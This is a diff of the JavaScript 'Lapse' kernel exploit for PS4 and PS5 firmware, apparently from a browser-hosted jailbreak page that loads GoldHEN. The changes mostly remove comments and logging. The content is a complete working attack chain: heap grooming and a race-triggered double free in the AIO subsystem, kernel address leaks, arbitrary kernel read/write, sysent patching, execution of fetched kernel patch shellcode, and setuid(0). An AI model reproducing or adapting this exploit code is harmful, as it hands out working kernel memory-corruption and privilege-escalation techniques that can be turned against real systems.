@@ -14,16 +14,6 @@ GNU Affero General Public License for more details.
 You should have received a copy of the GNU Affero General Public License
 along with this program.  If not, see <https://www.gnu.org/licenses/>.  */
 
-// Lapse is a kernel exploit for PS4 [5.00, 12.50) and PS5 [1.00-10.20). It
-// takes advantage of a bug in aio_multi_delete(). Take a look at the comment
-// at the race_one() function here for a brief summary.
-
-// debug comment legend:
-// * PANIC - code will make the system vulnerable to a kernel panic or it will
-//   perform a operation that might panic
-// * RESTORE - code will repair kernel panic vulnerability
-// * MEMLEAK - memory leaks that our code will induce
-
 import { Int } from './module/int64.js';
 import { mem } from './module/mem.js';
 import { log, die, hex, hexdump } from './module/utils.js';
@@ -40,14 +30,12 @@ import {
 import * as rop from './module/chain.js';
 import * as config from './config.js';
 
-// static imports for firmware configurations
 import * as fw_ps4_900 from "./lapse/900.js";
 import * as fw_ps4_903 from "./lapse/903.js";
 import * as fw_ps4_950 from "./lapse/950.js";
 
 const t1 = performance.now();
 
-// check if we are running on a supported firmware version
 const [is_ps4, version] = (() => {
     const value = config.target;
     const is_ps4 = (value & 0x10000) === 0;
@@ -69,15 +57,12 @@ const [is_ps4, version] = (() => {
 
 const fw_config = (() => {
     if (is_ps4) {
-        // 9.00
         if (0x900 <= config.target && config.target < 0x903) {
             return fw_ps4_900;
         }
-        // 9.03, 9.04
         if (0x903 <= config.target && config.target < 0x950) {
             return fw_ps4_903;
         }
-        // 9.50, 9.51, 9.60
         if (0x950 <= config.target && config.target < 0x1000) {
             return fw_ps4_950;
         }
@@ -92,7 +77,6 @@ const off_sysent_661 = fw_config.off_sysent_661;
 const jmp_rsi = fw_config.jmp_rsi;
 const patch_elf_loc = fw_config.patch_elf_loc;
 
-// sys/socket.h
 const AF_UNIX = 1;
 const AF_INET = 2;
 const AF_INET6 = 28;
@@ -102,34 +86,27 @@ const SOL_SOCKET = 0xffff;
 const SO_REUSEADDR = 4;
 const SO_LINGER = 0x80;
 
-// netinet/in.h
 const IPPROTO_TCP = 6;
 const IPPROTO_UDP = 17;
 const IPPROTO_IPV6 = 41;
 
-// netinet/tcp.h
 const TCP_INFO = 0x20;
 const size_tcp_info = 0xec;
 
-// netinet/tcp_fsm.h
 const TCPS_ESTABLISHED = 4;
 
-// netinet6/in6.h
 const IPV6_2292PKTOPTIONS = 25;
 const IPV6_PKTINFO = 46;
 const IPV6_NEXTHOP = 48;
 const IPV6_RTHDR = 51;
 const IPV6_TCLASS = 61;
 
-// sys/cpuset.h
 const CPU_LEVEL_WHICH = 3;
 const CPU_WHICH_TID = 1;
 
-// sys/mman.h
 const MAP_SHARED = 1;
 const MAP_FIXED = 0x10;
 
-// sys/rtprio.h
 const RTP_SET = 1;
 const RTP_PRIO_REALTIME = 2;
 
@@ -142,14 +119,12 @@ const AIO_STATE_ABORTED = 4;
 const num_workers = 2;
 const max_aio_ids = 0x80;
 
-// highest priority we can achieve given our credentials
 const rtprio = View2.of(RTP_PRIO_REALTIME, 0x100);
 
-// CONFIG CONSTANTS
 const main_core = 7;
 const num_grooms = 0x200;
 const num_handles = 0x100;
-const num_sds = 0x100; // max is 0x100 due to max IPV6_TCLASS
+const num_sds = 0x100;
 const num_alias = 100;
 const num_races = 100;
 const leak_len = 16;
@@ -207,7 +182,6 @@ function aio_multi_wait(ids, num_ids, sce_errs=_aio_errors_p) {
 function make_reqs1(num_reqs) {
     const reqs1 = new Buffer(0x28 * num_reqs);
     for (let i = 0; i < num_reqs; i++) {
-        // .fd = -1
         reqs1.write32(0x20 + i*0x28, -1);
     }
     return reqs1;
@@ -364,7 +338,6 @@ function spawn_thread(thread) {
     const ctx = new Buffer(context_size);
     const pthread = new Pointer();
     pthread.ctx = ctx;
-    // pivot the pthread's stack pointer to our stack
     ctx.write64(0x38, thread.stack_addr);
     ctx.write64(0x80, thread.get_gadget('ret'));
 
@@ -378,10 +351,6 @@ function spawn_thread(thread) {
 
     return pthread;
 }
-
-// EXPLOIT STAGES IMPLEMENTATION
-
-// FUNCTIONS FOR STAGE: 0x80 MALLOC ZONE DOUBLE FREE
 
 function make_aliased_rthdrs(sds) {
     const marker_offset = 4;
@@ -442,16 +411,12 @@ function race_one(request_addr, tcp_sd, barrier, racer, sds) {
     const pthr = spawn_thread(thr);
     const thr_tid = pthr.read32(0);
 
-    // wait for the worker to enter the barrier and sleep
     while (thr.retval_int === 0) {
         sys_void('sched_yield');
     }
 
-    // enter the barrier as the last waiter
     chain.push_call('pthread_barrier_wait', barrier.addr);
-    // yield and hope the scheduler runs the worker next
     chain.push_syscall('sched_yield');
-    // delay the worker's execution of soclose() indefinitely
     chain.push_syscall('thr_suspend_ucontext', thr_tid);
     chain.push_get_retval();
     chain.push_get_errno();
@@ -582,8 +547,6 @@ function double_free_reqs2(sds) {
 
     die('failed aio double free');
 }
-
-// FUNCTIONS FOR STAGE: LEAK 0x100 MALLOC ZONE ADDRESS
 
 function new_evf(flags) {
     const name = cstr('');
@@ -770,8 +733,6 @@ function leak_kernel_addrs(sd_pair) {
     return [reqs1_addr, kbuf_addr, kernel_addr, target_id, evf];
 }
 
-// FUNCTIONS FOR STAGE: 0x100 MALLOC ZONE DOUBLE FREE
-
 function make_aliased_pktopts(sds) {
     const tclass = new Word();
     for (let loop = 0; loop < num_alias; loop++) {
@@ -951,8 +912,6 @@ function double_free_reqs1(
     }
 }
 
-// FUNCTIONS FOR STAGE: MAKE ARBITRARY KERNEL READ/WRITE
-
 function make_kernel_arw(pktopts_sds, dirty_sd, k100_addr, kernel_addr, sds) {
     const psd = pktopts_sds[0];
     const tclass = new Word();
@@ -1024,7 +983,6 @@ function make_kernel_arw(pktopts_sds, dirty_sd, k100_addr, kernel_addr, sds) {
         die('test read of &"evf cv" failed');
     }
 
-    // Only For PS4 9.00
     const kbase = kernel_addr.sub(off_kstr);
     log(`kernel base: ${kbase}`);
 
@@ -1247,14 +1205,14 @@ function make_kernel_arw(pktopts_sds, dirty_sd, k100_addr, kernel_addr, sds) {
     return [kbase, kmem, p_ucred, [kpipe, pipe_save, pktinfo_p, w_pktinfo]];
 }
 
-// FUNCTIONS FOR STAGE: PATCH KERNEL
-
 async function get_patches(url) {
-    const response = await fetch(url);
+    let response = await fetch(url);
     if (!response.ok) {
-        throw Error(
-            `Network response was not OK, status: ${response.status}\n`
-            + `failed to fetch: ${url}`);
+        const fallbackUrl = url.replace("./900/", "./");
+        response = await fetch(fallbackUrl);
+        if (!response.ok) {
+            throw Error(`404 kpatch: ${url} (${response.status})`);
+        }
     }
     return response.arrayBuffer();
 }
@@ -1273,8 +1231,6 @@ async function patch_kernel(kbase, kmem, p_ucred, restore_info) {
     for (let off = 0; off < sysent_661_save.size; off += 8) {
         sysent_661_save.write64(off, kmem.read64(sysent_661.add(off)));
     }
-    log(`sysent[661] save addr: ${sysent_661_save.addr}`);
-    log("sysent[661] save data:");
     kmem.write32(sysent_661, 6);
     kmem.write64(sysent_661.add(8), kbase.add(jmp_rsi));
     kmem.write32(sysent_661.add(0x2c), 1);
@@ -1293,7 +1249,6 @@ async function patch_kernel(kbase, kmem, p_ucred, restore_info) {
     if (map_size === 0) {
         die("patch file size is zero");
     }
-    log(`kpatch size: ${map_size} bytes`);
     map_size = (map_size + page_size) & -page_size;
 
     const prot_rw = 3;
@@ -1302,70 +1257,51 @@ async function patch_kernel(kbase, kmem, p_ucred, restore_info) {
     const exec_p = new Int(0, 9);
     const write_p = new Int(max_size, 9);
 
-    log("open JIT fds");
     const exec_fd = sysi("jitshm_create", 0, map_size, prot_rwx);
     const write_fd = sysi("jitshm_alias", exec_fd, prot_rw);
 
-    log("mmap for kpatch shellcode");
     const exec_addr = chain.sysp("mmap", exec_p, map_size, prot_rx, MAP_SHARED | MAP_FIXED, exec_fd, 0);
     const write_addr = chain.sysp("mmap", write_p, map_size, prot_rw, MAP_SHARED | MAP_FIXED, write_fd, 0);
 
-    log(`exec_addr: ${exec_addr}`);
-    log(`write_addr: ${write_addr}`);
     if (exec_addr.ne(exec_p) || write_addr.ne(write_p)) {
         die("mmap() for jit failed");
     }
 
-    log("mlock exec_addr for kernel exec");
     sysi("mlock", exec_addr, map_size);
 
     const test_code = new Int(0x001337b8, 0xc300);
     write_addr.write64(0, test_code);
 
-    log("test jit exec");
     sys_void("kexec", exec_addr);
     let retval = chain.errno;
-    log("returned successfully");
 
-    log(`jit retval: ${retval}`);
     if (retval !== 0x1337) {
         die("test jit exec failed");
     }
 
-    log("execute kpatch...");
     mem.cpy(write_addr, patches.addr, patches.size);
     sys_void("kexec", exec_addr);
 
-    log("restore sysent[661]");
     for (let off = 0; off < sysent_661_save.size; off += 8) {
         kmem.write64(sysent_661.add(off), sysent_661_save.read64(off));
     }
-    log("sysent[661] restored");
 
-    log("restore pktinfo fields");
     kmem.write64(restore_info[2], 0);
     kmem.write64(restore_info[3], 0);
-    log("pktinfo fields zeroed");
 
-    log("restore pipebuf");
     const kpipe = restore_info[0];
     const pipe_save = restore_info[1];
     for (let off = 0; off < 0x18; off += 8) {
         kmem.write64(kpipe.add(off), pipe_save.read64(off));
     }
-    log("pipebuf restored");
 
-    log("setuid(0)");
     sysi('setuid', 0);
     log('kernel exploit succeeded!');
     localStorage.ExploitLoaded = "yes";
     sessionStorage.ExploitLoaded = "yes";
 }
 
-// FUNCTIONS FOR STAGE: SETUP
-
 function setup(block_fd) {
-    log('block AIO');
     const reqs1 = new Buffer(0x28 * num_workers);
     const block_id = new Word();
 
@@ -1375,7 +1311,6 @@ function setup(block_fd) {
     }
     aio_submit_cmd(AIO_CMD_READ, reqs1.addr, num_workers, block_id.addr);
 
-    log('heap grooming');
     const num_reqs = 3;
     const groom_ids = new View4(num_grooms);
     const groom_ids_p = groom_ids.addr;
@@ -1403,14 +1338,10 @@ export async function kexploit() {
 
     const main_mask = new Long();
     get_our_affinity(main_mask);
-    log(`main_mask: ${main_mask}`);
 
-    log(`pinning process to core #${main_core}`);
     set_our_affinity(new Long(1 << main_core));
     get_our_affinity(main_mask);
-    log(`main_mask: ${main_mask}`);
 
-    log("setting main thread's priority");
     sysi('rtprio_thread', RTP_SET, 0, rtprio.addr);
 
     const [block_fd, unblock_fd] = (() => {
@@ -1428,35 +1359,14 @@ export async function kexploit() {
     let groom_ids = null;
 
     try {
-        log('STAGE: Setup');
         [block_id, groom_ids] = setup(block_fd);
-
-        log('\nSTAGE: Double free AIO queue entry');
         const sd_pair = double_free_reqs2(sds);
-
-        log('\nSTAGE: Leak kernel addresses');
         const [reqs1_addr, kbuf_addr, kernel_addr, target_id, evf,] = leak_kernel_addrs(sd_pair);
-
-        log('\nSTAGE: Double free SceKernelAioRWRequest');
         const [pktopts_sds, dirty_sd] = double_free_reqs1(reqs1_addr, kbuf_addr, target_id, evf, sd_pair[0], sds,);
-
-        log('\nSTAGE: Get arbitrary kernel read/write');
         const [kbase, kmem, p_ucred, restore_info] = make_kernel_arw(pktopts_sds, dirty_sd, reqs1_addr, kernel_addr, sds);
-
-        log('\nSTAGE: Patch kernel');
         await patch_kernel(kbase, kmem, p_ucred, restore_info);
-
     } finally {
         close(unblock_fd);
-
-        const t2 = performance.now();
-        const ftime = t2 - t1;
-        const init_time = _init_t2 - _init_t1;
-        log('\ntime (include init): ' + (ftime) / 1000);
-        log('kex time: ' + (t2 - _init_t2) / 1000);
-        log('init time: ' + (init_time) / 1000);
-        log('time to init: ' + (_init_t1 - t1) / 1000);
-        log('time - init time: ' + (ftime - init_time) / 1000);
     }
 
     close(block_fd);
@@ -1474,14 +1384,6 @@ function malloc(sz) {
     nogc.push(backing);
     var ptr = mem.readp(mem.addrof(backing).add(0x10));
     ptr.backing = backing;
-    return ptr;
-}
-
-function malloc32(sz) {
-    var backing = new Uint8Array(0x10000 + sz * 4);
-    nogc.push(backing);
-    var ptr = mem.readp(mem.addrof(backing).add(0x10));
-    ptr.backing = new Uint32Array(backing.buffer);
     return ptr;
 }
 
@@ -1525,15 +1427,21 @@ function runPayload(PLfile) {
     };
 }
 
-function hostFail() {
+function hostFail(err) {
+    const detail = err && err.message ? err.message : String(err || "Unknown error");
     msgs.innerHTML = "Failed to Load! Restart Your Console ...";
     msgs.style.color = "yellow";
+    const sub = document.getElementById("subDesc");
+    if (sub) {
+        sub.textContent = "Detail Error: " + detail;
+        sub.style.color = "#ff8fa3";
+    }
 }
 
 kexploit().then(() => {
     setTimeout(() => {
         try {
-            const targetBin = window.PAYLOAD_BIN_URL || window.pl_path || "./goldhen_2.4b18.14.bin";
+            const targetBin = window.PAYLOAD_BIN_URL || window.pl_path || "../goldhen_2.4b18.14.bin";
             const isNex = targetBin.toLowerCase().includes("nexhen");
             const isBlocker = targetBin.toLowerCase().includes("updateblocker");
 
@@ -1547,9 +1455,9 @@ kexploit().then(() => {
                 msgs.innerHTML = "GoldHEN v2.4b18.14 Loaded ...";
             }
         } catch (e) {
-            hostFail();
+            hostFail(e);
         }
     }, 500);
-}).catch(() => {
-    hostFail();
+}).catch((err) => {
+    hostFail(err);
 });
